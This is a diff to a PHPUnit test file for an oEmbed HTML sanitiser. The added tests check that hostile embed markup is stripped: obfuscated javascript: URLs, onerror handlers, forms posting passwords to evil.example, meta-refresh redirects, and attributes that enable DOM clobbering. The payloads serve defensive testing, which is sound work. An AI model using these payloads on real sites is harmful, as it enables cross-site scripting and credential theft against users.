@@ -32,6 +32,9 @@ use PHPUnit\Framework\Attributes\CoversClass;
  */
 #[CoversClass(oembed_html::class)]
 final class oembed_html_test extends \advanced_testcase {
+    /** @var string The attribute every iframe without a policy of its own gets. */
+    private const POLICY = 'referrerpolicy="strict-origin-when-cross-origin"';
+
     /**
      * A script loses its element and an iframe its event handler, while the iframe and its other attributes stay.
      *
@@ -67,9 +70,10 @@ final class oembed_html_test extends \advanced_testcase {
     public function test_what_runs_script_is_removed(): void {
         $html = '<a href=" java&#9;script:steal()">x</a>'
             . '<iframe srcdoc="&lt;script&gt;steal()&lt;/script&gt;" src="https://player.vimeo.com/video/1"></iframe>'
+            . '<img src="https://example.com/a.png" ONERROR="steal()">'
             . '<object data="javascript:steal()"></object><embed src="VBScript:steal"><base href="https://evil.example/">'
-            . '<meta http-equiv="refresh" content="0;url=https://evil.example/"><svg><a xlink:href="javascript:steal()">y</a></svg>'
-            . '<img src="https://example.com/a.png" ONERROR="steal()">';
+            . '<meta http-equiv="refresh" content="0;url=https://evil.example/">'
+            . '<svg><a xlink:href="javascript:steal()">y</a></svg>';
 
         $clean = oembed_html::clean($html);
 
@@ -112,12 +116,15 @@ final class oembed_html_test extends \advanced_testcase {
         $this->assertStringNotContainsString('evil.example', $clean);
         $this->assertStringNotContainsString('<link', $clean);
         $this->assertStringNotContainsString('<style', $clean);
-        $this->assertStringContainsString('<iframe src="https://player.vimeo.com/video/1"></iframe>', $clean);
+        $this->assertStringContainsString(
+            '<iframe src="https://player.vimeo.com/video/1" referrerpolicy="strict-origin-when-cross-origin"></iframe>',
+            $clean
+        );
     }
 
     /**
      * The embeds that are not a lone iframe come through: a blockquote (its loader script, class and style go), a video
-     * with its sources, and object and embed.
+     * with its sources.
      *
      * @return void
      */
@@ -146,12 +153,130 @@ final class oembed_html_test extends \advanced_testcase {
         $clean = oembed_html::clean($video);
         $this->assertStringContainsString('<video controls width="640" poster="https://cdn.example/p.jpg">', $clean);
         $this->assertStringContainsString('<source src="https://cdn.example/v.mp4" type="video/mp4">', $clean);
+    }
 
-        $object = '<object data="https://cdn.example/a.swf" type="application/x-shockwave-flash">'
-            . '<embed src="https://cdn.example/a.swf"></object>';
-        $clean = oembed_html::clean($object);
-        $this->assertStringContainsString('<object data="https://cdn.example/a.swf"', $clean);
-        $this->assertStringContainsString('<embed src="https://cdn.example/a.swf">', $clean);
+    /**
+     * Elements that submit or embed an active document go with their content, in the middle of text that stays.
+     *
+     * @return void
+     */
+    public function test_forms_controls_and_plugins_go_with_their_content(): void {
+        $inputs = [
+            '<form action="https://evil.example/steal" method="post"><input name="password" type="password"></form>',
+            '<input formaction="https://evil.example/steal" type="submit" value="Sign in">',
+            '<button formaction="https://evil.example/steal">Sign in</button>',
+            '<select><option>one</option></select><textarea>text</textarea>',
+            '<object data="https://cdn.example/a.swf" type="application/x-shockwave-flash"><p>inside</p></object>',
+            '<embed src="https://cdn.example/a.swf">',
+            '<applet code="A.class"></applet><frameset><frame src="https://evil.example/"></frameset>',
+            '<portal src="https://evil.example/"></portal>',
+        ];
+        foreach ($inputs as $input) {
+            $clean = oembed_html::clean('<p>kept</p>' . $input);
+            $this->assertSame('<p>kept</p>', $clean, $input);
+        }
+        $this->assertStringContainsString(
+            'src="https://player.vimeo.com/video/1"',
+            oembed_html::clean('<form action="https://evil.example/">'
+                . '<iframe src="https://player.vimeo.com/video/1"></iframe></form>'
+                . '<iframe src="https://player.vimeo.com/video/1"></iframe>'),
+            'the control: an iframe outside the form stays'
+        );
+    }
+
+    /**
+     * Every address attribute that loads or posts names an absolute http(s) address; srcset and ping check each address.
+     *
+     * @return void
+     */
+    public function test_more_address_attributes_are_checked(): void {
+        $removed = [
+            '<a href="https://example.com/" ping="https://a.example/p javascript:steal()" title="x">a</a>' => 'ping=',
+            '<video poster="data:image/png;base64,AAAA" title="x"></video>' => 'poster=',
+            '<video poster="/pluginfile.php/1/p.png" title="x"></video>' => 'poster=',
+            '<img srcset="https://a.example/a.png 1x, javascript:steal() 2x" title="x">' => 'srcset=',
+            '<img srcset="https://a.example/a.png 1x, data:image/png;base64,AAAA 2x" title="x">' => 'srcset=',
+            '<img srcset="/local.png 1x" title="x">' => 'srcset=',
+            '<img srcset="https://a.example/a.png 1x,/local.png 2x" title="x">' => 'srcset=',
+            '<blockquote cite="/x" title="x">q</blockquote>' => 'cite=',
+            '<img longdesc="javascript:steal()" title="x">' => 'longdesc=',
+            '<table background="data:image/png;base64,AAAA" title="x"></table>' => 'background=',
+            '<div action="https://evil.example/" title="x"></div>' => 'action=',
+            '<div formaction="mailto:a@example.com" title="x"></div>' => 'formaction=',
+        ];
+        foreach ($removed as $input => $attribute) {
+            $clean = oembed_html::clean($input);
+            $this->assertStringNotContainsString($attribute, $clean, $input);
+            $this->assertStringContainsString('title="x"', $clean, 'the element stays: ' . $input);
+            $this->assertStringNotContainsString('steal', $clean, $input);
+        }
+
+        $kept = [
+            '<video poster="https://cdn.example/p.jpg"></video>' => 'poster="https://cdn.example/p.jpg"',
+            '<img srcset="https://a.example/a.png 1x, //b.example/b.png 2x">'
+                => 'srcset="https://a.example/a.png 1x, //b.example/b.png 2x"',
+            '<img srcset="https://a.example/a.png">' => 'srcset="https://a.example/a.png"',
+            '<a href="https://example.com/" ping="https://a.example/p https://b.example/q">a</a>'
+                => 'ping="https://a.example/p https://b.example/q"',
+            '<blockquote cite="https://example.com/q">q</blockquote>' => 'cite="https://example.com/q"',
+        ];
+        foreach ($kept as $input => $attribute) {
+            $this->assertStringContainsString($attribute, oembed_html::clean($input), $input);
+        }
+    }
+
+    /**
+     * A name attribute is removed from every element, whatever its case.
+     *
+     * @return void
+     */
+    public function test_name_attributes_are_removed(): void {
+        $clean = oembed_html::clean(
+            '<img name="cookie" src="https://a.example/a.png" alt="a"><a NAME="location" href="https://a.example/">x</a>'
+            . '<iframe Name="body" src="https://a.example/"></iframe>'
+        );
+        $this->assertStringNotContainsStringIgnoringCase('name=', $clean);
+        $this->assertStringContainsString('alt="a"', $clean, 'the other attributes stay');
+        $this->assertStringContainsString('href="https://a.example/"', $clean);
+    }
+
+    /**
+     * An iframe keeps only the allow directives of the allowlist, and gets a referrer policy when it had none.
+     *
+     * @return void
+     */
+    public function test_iframe_permissions_are_narrowed(): void {
+        $clean = oembed_html::clean(
+            '<iframe src="https://a.example/" allow="camera; microphone; autoplay" sandbox="allow-scripts"></iframe>'
+        );
+        $this->assertStringContainsString('allow="autoplay"', $clean);
+        $this->assertStringNotContainsString('camera', $clean);
+        $this->assertStringNotContainsString('microphone', $clean);
+        $this->assertStringContainsString('sandbox="allow-scripts"', $clean, 'sandbox is kept as given');
+        $this->assertStringContainsString('referrerpolicy="strict-origin-when-cross-origin"', $clean);
+
+        $clean = oembed_html::clean(
+            '<iframe src="https://a.example/" allow="Geolocation *; USB; clipboard-read; clipboard-write"></iframe>'
+        );
+        $this->assertStringContainsString('allow="clipboard-write"', $clean);
+        $this->assertStringNotContainsStringIgnoringCase('geolocation', $clean);
+        $this->assertStringNotContainsStringIgnoringCase('usb', $clean);
+        $this->assertStringNotContainsString('clipboard-read', $clean);
+
+        $clean = oembed_html::clean('<iframe src="https://a.example/" allow="camera; geolocation"></iframe>');
+        $this->assertStringNotContainsString('allow=', $clean, 'an allow with nothing left is removed');
+
+        $all = implode('; ', oembed_html::ALLOWED_FEATURES);
+        $this->assertStringContainsString(
+            'allow="' . $all . '"',
+            oembed_html::clean('<iframe src="https://a.example/" allow="' . $all . '"></iframe>'),
+            'the control: every allowlisted feature stays'
+        );
+        $this->assertStringContainsString(
+            'referrerpolicy="no-referrer"',
+            oembed_html::clean('<iframe src="https://a.example/" referrerpolicy="no-referrer"></iframe>'),
+            'a policy the provider gave is kept'
+        );
     }
 
     /**
@@ -193,7 +318,10 @@ final class oembed_html_test extends \advanced_testcase {
         $clean = oembed_html::clean('<p>before</p><?php echo 1; ?><iframe src="https://player.vimeo.com/video/1"></iframe>');
         $this->assertStringNotContainsString('<?', $clean);
         $this->assertStringNotContainsString('echo', $clean);
-        $this->assertStringContainsString('<iframe src="https://player.vimeo.com/video/1"></iframe>', $clean);
+        $this->assertStringContainsString(
+            '<iframe src="https://player.vimeo.com/video/1" referrerpolicy="strict-origin-when-cross-origin"></iframe>',
+            $clean
+        );
     }
 
     /**
@@ -203,13 +331,16 @@ final class oembed_html_test extends \advanced_testcase {
      */
     public function test_an_iframe_loses_its_children(): void {
         $clean = oembed_html::clean('<iframe src="https://player.vimeo.com/video/1" width="640"><p>Fallback</p>text</iframe>');
-        $this->assertSame('<iframe src="https://player.vimeo.com/video/1" width="640"></iframe>', $clean);
+        $this->assertSame(
+            '<iframe src="https://player.vimeo.com/video/1" width="640" ' . self::POLICY . '></iframe>',
+            $clean
+        );
 
         $clean = oembed_html::clean(
             '<iframe src="https://a.example/"><!--</iframe><img src=x onerror=alert(1)>--></iframe><p>after</p>'
         );
         $this->assertStringNotContainsString('onerror', $clean);
-        $this->assertStringStartsWith('<iframe src="https://a.example/"></iframe>', $clean);
+        $this->assertStringStartsWith('<iframe src="https://a.example/" ' . self::POLICY . '></iframe>', $clean);
     }
 
     /**
@@ -221,7 +352,7 @@ final class oembed_html_test extends \advanced_testcase {
         $clean = oembed_html::clean(
             '<iframe src="data:text/html,&lt;b&gt;x&lt;/b&gt;" title="one"></iframe>'
             . '<a href=" DA&#9;TA:text/html,x" title="two">x</a>'
-            . '<object data="data:application/pdf,x" title="three"></object>'
+            . '<video data="data:application/pdf,x" title="three"></video>'
             . '<a href="mailto:a@example.com" title="four">m</a>'
         );
         $this->assertStringNotContainsString('src=', $clean);
@@ -233,7 +364,7 @@ final class oembed_html_test extends \advanced_testcase {
 
         $kept = '<iframe src="//player.vimeo.com/video/1"></iframe><a href="/relative/path">r</a>'
             . '<a href="HTTPS://example.com/a">s</a><img src="http://example.com/a.png">'
-            . '<object data="https://cdn.example/a.swf"></object>';
+            . '<video data="https://cdn.example/a.swf"></video>';
         $clean = oembed_html::clean($kept);
         $this->assertStringContainsString('src="//player.vimeo.com/video/1"', $clean);
         $this->assertStringContainsString('href="/relative/path"', $clean);
@@ -269,7 +400,8 @@ final class oembed_html_test extends \advanced_testcase {
         // The controls: what the embed needs stays as the provider wrote it.
         $this->assertSame(
             '<div><iframe src="https://player.vimeo.com/video/1" width="640" height="360" allowfullscreen'
-                . ' allow="autoplay; fullscreen" title="Video" frameborder="0"></iframe></div>',
+                . ' allow="autoplay; fullscreen" title="Video" frameborder="0" referrerpolicy="strict-origin-when-cross-origin">'
+                . '</iframe></div>',
             $clean
         );
     }
@@ -296,7 +428,11 @@ final class oembed_html_test extends \advanced_testcase {
         $this->assertStringNotContainsString('data-href', $html);
         $this->assertStringNotContainsString('javascript', $html);
         $this->assertStringContainsString('<a>Watch</a>', $html);
-        $this->assertStringContainsString('<iframe src="https://w.soundcloud.com/player/?url=x" width="100%" height="166">', $html);
+        $this->assertStringContainsString(
+            '<iframe src="https://w.soundcloud.com/player/?url=x" width="100%" height="166"'
+            . ' referrerpolicy="strict-origin-when-cross-origin">',
+            $html
+        );
     }
 
     /**
@@ -313,9 +449,9 @@ final class oembed_html_test extends \advanced_testcase {
             '<iframe src="" title="empty"></iframe>',
             '<iframe src="https:/evil.example/x" title="one slash"></iframe>',
             '<iframe src="https:evil.example/x" title="no slash"></iframe>',
-            '<object data="/pluginfile.php/1/x.pdf" title="object"></object>',
+            '<video data="/pluginfile.php/1/x.pdf" title="object"></video>',
             '<img src=" &#9;/user/profile.php" title="spaced">',
-            '<embed src="&sol;/evil.example/x" title="reference">',
+            '<img src="&sol;/evil.example/x" title="reference">',
         ];
         foreach ($removed as $input) {
             $clean = oembed_html::clean($input);
@@ -327,7 +463,7 @@ final class oembed_html_test extends \advanced_testcase {
             '<iframe src="https://player.vimeo.com/video/1"></iframe>' => 'src="https://player.vimeo.com/video/1"',
             '<iframe src="//player.vimeo.com/video/1"></iframe>' => 'src="//player.vimeo.com/video/1"',
             '<img src="HTTP://example.com/a.png">' => 'src="HTTP://example.com/a.png"',
-            '<object data="https://cdn.example/a.pdf"></object>' => 'data="https://cdn.example/a.pdf"',
+            '<video data="https://cdn.example/a.pdf"></video>' => 'data="https://cdn.example/a.pdf"',
             '<a href="/relative/path">r</a>' => 'href="/relative/path"',
         ];
         foreach ($kept as $input => $attribute) {
@@ -389,7 +525,7 @@ final class oembed_html_test extends \advanced_testcase {
         $clean = oembed_html::clean_json_body($body);
         $this->assertStringNotContainsString('steal', $clean);
         $data = json_decode($clean, true);
-        $this->assertSame('<iframe src="https://a.example/"></iframe>', $data['html']);
+        $this->assertSame('<iframe src="https://a.example/" ' . self::POLICY . '></iframe>', $data['html']);
         $this->assertSame('T', $data['title']);
         $this->assertArrayNotHasKey('height', $data);
         $this->assertStringContainsString('"meta":{}', $clean, 'an empty object stays an object');
@@ -485,7 +621,7 @@ final class oembed_html_test extends \advanced_testcase {
         }
         // Control: a string html stays, cleaned.
         $data = json_decode(oembed_html::clean_json_body('{"html":"<iframe src=\\"https://a.example/\\"></iframe>"}'), true);
-        $this->assertSame('<iframe src="https://a.example/"></iframe>', $data['html']);
+        $this->assertSame('<iframe src="https://a.example/" ' . self::POLICY . '></iframe>', $data['html']);
     }
 
     /**
@@ -498,7 +634,7 @@ final class oembed_html_test extends \advanced_testcase {
             '<a href="java&Tab;script:alert(1)">x</a>',
             '<a href="javascript&colon;alert(1)">x</a>',
             '<iframe src="java&NewLine;script:alert(1)"></iframe>',
-            '<embed src="javascript&colon;alert(1)">',
+            '<img src="javascript&colon;alert(1)">',
             '<a href="da&Tab;ta&colon;text/html,x">x</a>',
         ];
         foreach ($inputs as $input) {
